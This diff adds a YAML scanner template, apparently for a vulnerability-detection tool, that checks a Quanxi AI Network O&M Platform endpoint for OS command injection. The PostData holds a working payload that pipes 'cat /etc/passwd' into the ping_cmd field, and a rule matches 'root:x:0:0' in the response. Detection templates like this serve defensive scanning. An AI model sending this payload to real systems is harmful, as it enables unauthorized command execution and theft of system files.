@@ -1,0 +1,70 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0116
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /nmss/cloud/Ajax/ajax_cloud_router_config.php
+    Headers: ""
+    PostData: ping_cmd=8.8.8.8|cat /etc/passwd>1.txt
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: root:x:0:0
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 全息AI网络运维平台ajax_cloud_router_config.php存在命令执行漏洞
+    Description: |-
+      全息AI网络运维平台 接口 /nmss/cloud/Ajax/ajax_cloud_router_config.php 存在命令执行漏洞，导致服务器沦陷。
+      载荷里执行的是 `/etc/passwd` 内容，响应体出现其输出特征即判定——命令执行结果回显是硬证据。
+      回显特征较短，若页面本身含相同字样可能误报（请人工复核命中证据）；目标禁用该命令/无回显时应改用反连（oob）类模版。
+    Solution: 禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+    AffectedProducts: 指纹："全息AI网络运维平台"
+  en:
+    Name: Quanxi AI Network O&M Platform ajax_cloud_router_config.php Command Execution Vulnerability
+    Description: |-
+      The Quanxi AI Network O&M Platform interface /nmss/cloud/Ajax/ajax_cloud_router_config.php has a command execution vulnerability, leading to full server compromise.
+      The payload reads the contents of `/etc/passwd`; judgment is made when the response body shows its output signature — an echoed command execution result is hard evidence.
+      The echo signature is short; false positives are possible if the page itself contains the same text (please review the matched evidence manually); when the target disables the command or there is no echo, switch to reverse-connection (OOB) style templates.
+    Solution: Do not concatenate user input into command execution functions (`system/exec/ProcessBuilder`); call them with an argument-array form and validate input against a whitelist; run the web process with reduced privileges.
+    AffectedProducts: 'Fingerprint: "全息AI网络运维平台"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
